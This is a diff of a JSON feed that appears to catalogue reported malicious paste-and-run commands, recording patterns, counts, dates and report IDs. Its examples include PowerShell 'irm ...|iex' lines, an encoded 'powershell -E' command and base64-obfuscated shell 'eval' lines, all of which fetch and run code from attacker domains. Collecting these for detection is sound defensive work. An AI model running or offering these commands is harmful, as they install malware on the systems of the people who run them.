@@ -475,10 +475,9 @@
     "Pattern": "irm '<URL>'|iex;",
     "DistinctPayloadCount": 56,
     "ReportCount": 56,
-    "FirstSeen": "2026-12-09T00:04:30.194000+00:00",
-    "LastSeen": "2026-12-15T18:59:20.421000+00:00",
+    "FirstSeen": "2026-12-09T02:23:42.197000+00:00",
+    "LastSeen": "2026-12-16T00:36:26.070000+00:00",
     "ReportIds": [
-      "cmxfd8wo801470omlemkwcqw1",
       "cmxfi7x3801a20omlob76oifw",
       "cmxfkd33j01bn0omlqyiauz29",
       "cmxfq5hhu01ks0omlfa36gt0b",
@@ -533,7 +532,8 @@
       "cmxochj6l16ol0omllqbun072",
       "cmxoci6ta16rn0oml765yvsr1",
       "cmxopieqy17920omll81ir14a",
-      "cmxp2ffdt17tv0omll23fllo8"
+      "cmxp2ffdt17tv0omll23fllo8",
+      "cmxpegxor003t0omlqg4yek2r"
     ],
     "PayloadExamples": [
       "irm 'browser.older-codes.beer/043a98a9ce8b5861'|iex;",
@@ -569,13 +569,13 @@
       "irm 'browser.older-codes.beer/e225ce7365973240'|iex;",
       "irm 'browser.older-codes.beer/e8d846900ef80a1f'|iex;",
       "irm 'browser.older-codes.beer/ef59d3f70bd33dc2'|iex;",
+      "irm 'browser.older-codes.beer/ef7c05542fd4ee11'|iex;",
       "irm 'browser.older-codes.beer/f8824f11ed36efb2'|iex;",
       "irm 'browser.older-codes.beer/fa3a631820548e62'|iex;",
       "irm 'browser.older-codes.beer/fb01f189f8fc668d'|iex;",
       "irm 'browser.older-codes.beer/fe9beac2b081b3f5'|iex;",
       "irm 'browser.older-codes.beer/ff806684d68193bf'|iex;",
       "irm 'cloflare-codes.beer/004892a6fb86ea72'|iex;",
-      "irm 'cloflare-codes.beer/2e229d5148cdda2f'|iex;",
       "irm 'cloflare-codes.beer/3391307b41b6502c'|iex;",
       "irm 'cloflare-codes.beer/351ad3c0234cb0f2'|iex;",
       "irm 'cloflare-codes.beer/374ccd64802eab8e'|iex;",
@@ -622,9 +622,9 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 6,
-    "ReportCount": 103,
+    "ReportCount": 104,
     "FirstSeen": "2026-12-09T16:05:30.569000+00:00",
-    "LastSeen": "2026-12-15T12:56:45.059000+00:00",
+    "LastSeen": "2026-12-16T00:36:36.224000+00:00",
     "ReportIds": [
       "cmxgbkrnc008c0omlcl6xyusd",
       "cmxggadu804w40omlzlpptnh5",
@@ -728,7 +728,8 @@
       "cmxnxpnhw13u50omlundfv0z5",
       "cmxnz8rsz14230oml1ujnohjt",
       "cmxo12n9h152o0omlysx5pkyh",
-      "cmxoph4uf177q0omlxmootkb8"
+      "cmxoph4uf177q0omlxmootkb8",
+      "cmxpeh5f8005y0omlgftc0f1c"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/ImmOdest-56ZF6F/b53d418e-edd8-4ba0-8323-66c09d3634fe/-/raw/main/701-c6116c93b4f3 | IEX",
@@ -933,6 +934,25 @@
     ]
   },
   {
+    "Pattern": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 7,
+    "FirstSeen": "2026-12-14T22:04:11.077000+00:00",
+    "LastSeen": "2026-12-16T00:36:31.306000+00:00",
+    "ReportIds": [
+      "cmxntlacc13iy0omlcqxlfkvk",
+      "cmxo26n9b15ah0omlmbma8jo7",
+      "cmxo41ktd15g60omlhl4rtw2b",
+      "cmxo5byjt15pe0omln1hv5gd8",
+      "cmxo6me6p15si0oml1g7ho1dx",
+      "cmxo7gvm015tn0omlktoa0zzj",
+      "cmxpeh1mg004k0omlglex193p"
+    ],
+    "PayloadExamples": [
+      "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42"
+    ]
+  },
+  {
     "Pattern": "iex(irm <URL>)",
     "DistinctPayloadCount": 1,
     "ReportCount": 6,
@@ -948,24 +968,6 @@
     ],
     "PayloadExamples": [
       "iex(irm nersdeoyioyrpr[.]com/h)"
-    ]
-  },
-  {
-    "Pattern": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 6,
-    "FirstSeen": "2026-12-14T22:04:11.077000+00:00",
-    "LastSeen": "2026-12-15T04:32:40.020000+00:00",
-    "ReportIds": [
-      "cmxntlacc13iy0omlcqxlfkvk",
-      "cmxo26n9b15ah0omlmbma8jo7",
-      "cmxo41ktd15g60omlhl4rtw2b",
-      "cmxo5byjt15pe0omln1hv5gd8",
-      "cmxo6me6p15si0oml1g7ho1dx",
-      "cmxo7gvm015tn0omlktoa0zzj"
-    ],
-    "PayloadExamples": [
-      "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42"
     ]
   },
   {
@@ -1222,19 +1224,6 @@
     ],
     "PayloadExamples": [
       "_7a3f=76c9323f324a;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8yYjY0MjMwNGFlNDcxZWI2ZGE5ZWIzYTY2NjE3MWM0Zjg2OTg3MzM1NzFhNWU5NjFhMWU2NGY3MzEwYWU1MmQ1Jyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\""
-    ]
-  },
-  {
-    "Pattern": "_939b=325892485e;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC83MGM4Zjk3NWNhMDM2YTYxYzVjODJjZTRmMjQwODNkMjU5MDU2YTM0MGVlNWQ4MjcxMThjZjkwMzU3NmQ3OTg3Jyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-09T00:07:06.509000+00:00",
-    "LastSeen": "2026-12-09T00:07:06.509000+00:00",
-    "ReportIds": [
-      "cmxfdc9dv014y0omli5bhglxo"
-    ],
-    "PayloadExamples": [
-      "_939b=325892485e;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC83MGM4Zjk3NWNhMDM2YTYxYzVjODJjZTRmMjQwODNkMjU5MDU2YTM0MGVlNWQ4MjcxMThjZjkwMzU3NmQ3OTg3Jyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\""
     ]
   },
   {
